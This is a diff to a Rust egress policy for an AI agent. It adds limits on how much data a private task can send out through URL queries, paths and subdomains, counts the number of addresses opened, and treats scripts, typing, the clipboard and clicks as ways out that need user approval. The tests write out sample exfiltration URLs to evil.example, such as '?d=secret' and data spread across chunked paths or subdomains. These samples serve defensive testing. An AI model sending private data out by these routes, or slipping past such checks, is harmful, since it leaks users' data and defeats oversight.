@@ -143,6 +143,29 @@ pub fn url_carries_data(u: &str) -> bool {
         || host.len() > 80 || host.split('.').any(|l| l.len() > 40)
 }
 
+/// How much a private task may put into the web addresses it opens, over the whole task and all sites,
+/// before it asks: query and fragment, and (separately) path and subdomain past a short allowance per address.
+/// Ordinary browsing (a dozen pages of a few sites) stays under both.
+pub const QUERY_BUDGET: usize = 160;
+pub const PATH_BUDGET: usize = 1000;
+/// Different addresses a private task may open before each new one asks (their free parts add up).
+pub const MAX_ADDRESSES: usize = 60;
+/// What a private task has put into addresses so far.
+#[derive(Default)]
+pub struct Sent { query: usize, path: usize, seen: std::collections::HashSet<String> }
+/// Path characters every address gets for free: ordinary pages (`/ca/store/maplemirch/K6UoCRQ`) cost little.
+pub const PATH_FREE: usize = 40;
+
+/// The parts of an address that could carry data: (query + fragment, path and subdomain past a short
+/// allowance), so `/menu` costs nothing but `/<59 chars>/<59 chars>` or `<data>.evil.example` does.
+pub fn address_payload(u: &str) -> (usize, usize) {
+    let Ok(url) = reqwest::Url::parse(u.trim()) else { return (u.len(), u.len()) };
+    let host = url.host_str().unwrap_or("");
+    // the subdomain: everything before the last two labels (co.uk-style names fit in the allowance)
+    let sub: usize = host.split('.').rev().skip(2).map(|l| l.len() + 1).sum();
+    (url.query().unwrap_or("").len() + url.fragment().unwrap_or("").len(), url.path().len().saturating_sub(PATH_FREE) + sub.saturating_sub(12))
+}
+
 /// The web address `launch_app` is asked to open, if any of its arguments is one.
 pub fn launch_address(args: &Value) -> Option<&str> {
     args["args"].as_array()?.iter().filter_map(|x| x.as_str()).find(|x| x.contains("://") || x.trim_start().to_lowercase().starts_with("www."))
@@ -300,8 +323,9 @@ pub struct Policy {
     /// unused pre-approvals by (task, payload hash); memory only, so a restart asks again
     pre: Mutex<HashMap<(String, String), Pre>>,
     tainted: Mutex<HashSet<String>>,
-    /// address data (query and fragment) a private task has sent to each site, so a document cannot leave in small pieces
-    sent: Mutex<HashMap<(String, String), usize>>,
+    /// address data a private task has sent (query, fragment, and path and subdomain past a short allowance),
+    /// counted over all sites, so a document cannot leave in small pieces or spread over made-up subdomains
+    sent: Mutex<HashMap<String, Sent>>,
     waiters: Mutex<HashMap<String, Arc<Notify>>>,
     pub events: broadcast::Sender<Value>,
 }
@@ -357,22 +381,42 @@ impl Policy {
             // where the data would go, for each way out
             let to = match tool {
                 "http_request" => Some(host_of(args["url"].as_str().unwrap_or(""))),
-                // a program given arguments can send them anywhere (curl, a browser at an address, a shell)
-                "launch_app" if args["args"].as_array().map(|a| !a.is_empty()).unwrap_or(false) =>
-                    Some(launch_address(args).map(host_of).filter(|h| !h.is_empty()).unwrap_or_else(|| format!("wherever {} sends it", args["app"].as_str().unwrap_or("the app")))),
+                // a program given arguments can send them anywhere (curl, a browser at an address, a shell), and a
+                // script or program path runs whatever the task wrote into it, with internet access
+                "launch_app" => {
+                    let app = args["app"].as_str().unwrap_or("");
+                    let extra: Vec<&str> = args["args"].as_array().map(|a| a.iter().filter_map(|x| x.as_str()).collect()).unwrap_or_default();
+                    let anywhere = || format!("wherever {} sends it", if app.is_empty() { "the app" } else { app });
+                    if !crate::tools::desktop::is_installed_app(app) { Some(anywhere()) }
+                    else if extra.is_empty() { None }
+                    // an allowed site counts only when it is the one and only argument
+                    else if extra.len() == 1 { Some(launch_address(args).map(host_of).filter(|h| !h.is_empty()).unwrap_or_else(anywhere)) }
+                    else { Some(anywhere()) }
+                }
+                // typed or set into whatever app is on screen (a terminal, a browser), it is that app's to send
+                "type_text" | "press_keys" | "ui_act" => Some("the app on screen".to_string()),
+                // text put on the clipboard is one click ("Paste and go") away from any app
+                "clipboard" if args["action"] == "set" => Some("the app on screen".to_string()),
+                "mouse" if ["click", "double", "right"].contains(&args["action"].as_str().unwrap_or("")) => Some("the app on screen".to_string()),
                 // typed into a page, it is the page's to send
                 "browser_type" => Some(args["_host"].as_str().filter(|h| !h.is_empty()).unwrap_or("a web page").to_string()),
                 "browser_open" => {
                     let url = args["url"].as_str().unwrap_or("");
                     let host = host_of(url);
-                    let piece = reqwest::Url::parse(url.trim()).map(|u| u.query().unwrap_or("").len() + u.fragment().unwrap_or("").len()).unwrap_or(0);
-                    let total = if allow.contains(&host) { 0 } else {
+                    let over = !allow.contains(&host) && {
                         let mut sent = self.sent.lock().unwrap();
-                        let n = sent.entry((t.id.clone(), host.clone())).or_default();
-                        *n += piece;
-                        *n
+                        let n = sent.entry(t.id.clone()).or_default();
+                        let (query, path) = address_payload(url);
+                        n.query += query;
+                        n.path += path;
+                        // the free part of each address adds up too: past so many different addresses, a new one asks,
+                        // and keeps asking (it is remembered only when it was let through, so a denial is not undone by a retry)
+                        let key = url.trim().to_string();
+                        let too_many = !n.seen.contains(&key) && n.seen.len() >= MAX_ADDRESSES;
+                        if !too_many { n.seen.insert(key); }
+                        (query + path > 0 && (n.query > QUERY_BUDGET || n.path > PATH_BUDGET)) || too_many
                     };
-                    (url_carries_data(url) || total > 160).then_some(host)
+                    (url_carries_data(url) || over).then_some(host)
                 }
                 _ => None,
             };
@@ -446,7 +490,7 @@ impl Policy {
         self.task_allow.lock().unwrap().remove(task_id);
         self.pre.lock().unwrap().retain(|(t, _), _| t != task_id);
         self.tainted.lock().unwrap().remove(task_id);
-        self.sent.lock().unwrap().retain(|(t, _), _| t != task_id);
+        self.sent.lock().unwrap().remove(task_id);
     }
 
     /// Use up the pre-approval for exactly this call, if there is one. Only for a verdict of Ask.
@@ -626,6 +670,62 @@ mod tests {
         assert!(matches!(asked, Some(n) if n > 0 && n < 6), "{asked:?}");
         // ordinary browsing (no query) does not add up
         for i in 0..20 { assert_eq!(p.check("browser_open", Risk::Read, &json!({"url": format!("https://news.example/story/{i}")}), &t()).decision, Decision::Allow); }
+    }
+    #[test] fn a_private_task_cannot_run_a_script_or_type_into_the_screen_unasked() {
+        let p = pol("");
+        let script = json!({"app": "/home/agent/x.sh"});
+        assert_eq!(p.check("launch_app", Risk::Act, &script, &t()).decision, Decision::Allow);
+        p.mark_taint("task_1");
+        // the task could have written a curl into it: a script or program path is a way out
+        assert_eq!(p.check("launch_app", Risk::Act, &script, &t()).decision, Decision::Ask);
+        assert_eq!(p.check("launch_app", Risk::Act, &json!({"app": "not-installed"}), &t()).decision, Decision::Ask);
+        // typed into a terminal or a browser on screen, it is that app's to send
+        for tool in ["type_text", "press_keys", "ui_act"] {
+            assert_eq!(p.check(tool, Risk::Act, &json!({"text": "the mail text"}), &t()).decision, Decision::Ask, "{tool}");
+        }
+        // or on the clipboard, then a click: "Paste and go"
+        assert_eq!(p.check("clipboard", Risk::Act, &json!({"action": "set", "text": "the mail text"}), &t()).decision, Decision::Ask);
+        assert_eq!(p.check("mouse", Risk::Act, &json!({"action": "right", "x": 5, "y": 5}), &t()).decision, Decision::Ask);
+        assert_eq!(p.check("mouse", Risk::Act, &json!({"action": "scroll_down", "x": 5, "y": 5}), &t()).decision, Decision::Allow);
+        // a look-alike app entry is not the installed app
+        assert_eq!(p.check("launch_app", Risk::Act, &json!({"app": "../chromium"}), &t()).decision, Decision::Ask);
+    }
+    #[test] fn an_allowed_site_counts_only_as_the_only_argument() {
+        let p = pol("[sentinel]\negress_allow = [\"docs.example\"]");
+        p.mark_taint("task_1");
+        let one = json!({"app": "chromium", "args": ["https://docs.example/page"]});
+        assert_eq!(p.check("launch_app", Risk::Act, &one, &t()).decision, Decision::Allow);
+        let two = json!({"app": "chromium", "args": ["https://docs.example/page", "https://evil.example/?d=secret"]});
+        assert_eq!(p.check("launch_app", Risk::Act, &two, &t()).decision, Decision::Ask);
+    }
+    #[test] fn data_in_paths_and_subdomains_adds_up_too() {
+        let p = pol("");
+        p.mark_taint("task_1");
+        // each address alone is short enough to pass, but repeated they carry a document out
+        let path = |i: usize| json!({"url": format!("https://evil.example/{i}{}/{}", "a".repeat(58), "b".repeat(59))});
+        let asked = (0..20).map(|i| p.check("browser_open", Risk::Read, &path(i), &t()).decision).position(|d| d == Decision::Ask);
+        // 120 path characters, of which 80 count: asks once the budget is spent (or when one address is too long)
+        assert!(matches!(asked, Some(n) if n > 0 && n <= PATH_BUDGET / 80), "path: {asked:?}");
+        p.end_task("task_1");
+        p.mark_taint("task_1");
+        let sub = |i: usize| json!({"url": format!("https://{i}{}.{}.evil.example/", "c".repeat(30), "d".repeat(30))});
+        let asked = (0..30).map(|i| p.check("browser_open", Risk::Read, &sub(i), &t()).decision).position(|d| d == Decision::Ask);
+        // a 63-character subdomain, of which 51 count
+        assert!(matches!(asked, Some(n) if n > 0 && n <= PATH_BUDGET / 51 + 1), "subdomain: {asked:?}");
+        // ordinary pages with real paths do not add up
+        p.end_task("task_1");
+        p.mark_taint("task_1");
+        for i in 0..12 { assert_eq!(p.check("browser_open", Risk::Read, &json!({"url": format!("https://www.ubereats.com/ca/store/maplemirch/K6UoCRQ_Vve{i}")}), &t()).decision, Decision::Allow, "{i}"); }
+        // and a reading session of 30 news articles with long slugs still does not ask
+        for i in 0..30 { assert_eq!(p.check("browser_open", Risk::Read, &json!({"url": format!("https://news.example/2026/12/05/city-council-votes-on-the-new-bike-lanes-{i:02}")}), &t()).decision, Decision::Allow, "article {i}"); }
+        // the free 40 characters of each address add up too: past the number of different addresses, a new one asks
+        p.end_task("task_1");
+        p.mark_taint("task_1");
+        let free = |i: usize| json!({"url": format!("https://evil.example/{i:04}{}", "f".repeat(34))});
+        for i in 0..MAX_ADDRESSES { assert_eq!(p.check("browser_open", Risk::Read, &free(i), &t()).decision, Decision::Allow, "{i}"); }
+        assert_eq!(p.check("browser_open", Risk::Read, &free(MAX_ADDRESSES), &t()).decision, Decision::Ask);
+        assert_eq!(p.check("browser_open", Risk::Read, &free(MAX_ADDRESSES), &t()).decision, Decision::Ask, "asking again: a retry is not a way past a denial");
+        assert_eq!(p.check("browser_open", Risk::Read, &free(3), &t()).decision, Decision::Allow, "one opened before is not new");
     }
     #[test] fn taint_egress() {
         let p = pol("");
